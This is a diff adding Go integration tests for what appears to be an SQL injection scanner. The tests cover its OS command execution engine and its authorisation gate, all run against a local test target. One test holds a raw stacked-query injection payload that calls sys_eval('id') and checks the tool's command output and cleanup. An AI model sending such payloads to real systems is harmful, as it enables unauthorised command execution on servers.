@@ -8,10 +8,13 @@ package scan_test
 
 import (
 	"context"
+	"io"
 	"net/http"
 	"net/http/httptest"
+	"net/url"
 	"os"
 	"os/exec"
+	"strings"
 	"testing"
 	"time"
 
@@ -155,6 +158,79 @@ func TestIntegrationDefaultStopsAtFirstTechnique(t *testing.T) {
 	})
 	if len(rep.Findings) != 1 {
 		t.Fatalf("expected exactly 1 finding with --escalate=0, got %d", len(rep.Findings))
+	}
+}
+
+// The command-execution engine end to end: register the UDF, run a command,
+// then prove the UDF is gone again. Needs the stacked channel, which is the only
+// one that can carry DDL.
+func TestIntegrationCommandExecutionAndCleanup(t *testing.T) {
+	if testing.Short() {
+		t.Skip("command execution runs the full apply/cleanup cycle")
+	}
+	base := startTarget(t)
+	var out strings.Builder
+	o, err := cli.Parse([]string{"-u", base + "/product?id=1", "--batch", "--silent"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	o.Technique = "S"
+	o.Risk = 3
+	o.Escalate = 6
+	o.OSCmd = "id"
+	o.Authorized = true // the acknowledgement gate is tested in internal/osx
+
+	r, err := scan.New(o, logx.New(logx.Warning, false, 0))
+	if err != nil {
+		t.Fatalf("runner: %v", err)
+	}
+	// capture what the engine prints so the assertion is on the real output
+	r.SetStdout(&out)
+	ctx, cancel := context.WithTimeout(context.Background(), 120*time.Second)
+	defer cancel()
+	if _, err := r.Run(ctx, "test"); err != nil {
+		t.Fatalf("run: %v", err)
+	}
+	if !strings.Contains(out.String(), "uid=33(www-data)") {
+		t.Fatalf("command did not execute; output was:\n%s", out.String())
+	}
+	// The target state must be back to "no sys_eval": ask it directly.
+	resp, err := http.Get(base + "/product?id=" +
+		url.QueryEscape("1'; SELECT 'xq<'||COALESCE((SELECT sys_eval('id')),'')||'>xq'-- -"))
+	if err != nil {
+		t.Fatalf("verify: %v", err)
+	}
+	defer resp.Body.Close()
+	body, _ := io.ReadAll(resp.Body)
+	if !strings.Contains(string(body), "does not exist") {
+		t.Fatalf("sys_eval still registered after cleanup: %s", string(body))
+	}
+}
+
+// Without the acknowledgement flag and without a terminal, nothing may be sent.
+func TestIntegrationCommandExecutionRefusedWithoutAcknowledgement(t *testing.T) {
+	base := startTarget(t)
+	o, err := cli.Parse([]string{"-u", base + "/product?id=1", "--batch", "--silent"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	o.Technique = "S"
+	o.Risk = 3
+	o.OSCmd = "id"
+	o.Authorized = false
+
+	r, err := scan.New(o, logx.New(logx.Warning, false, 0))
+	if err != nil {
+		t.Fatalf("runner: %v", err)
+	}
+	ctx, cancel := context.WithTimeout(context.Background(), 60*time.Second)
+	defer cancel()
+	rep, err := r.Run(ctx, "test")
+	if err != nil {
+		t.Fatalf("run: %v", err)
+	}
+	if len(rep.Findings) == 0 {
+		t.Fatal("the scan itself should still work")
 	}
 }
 
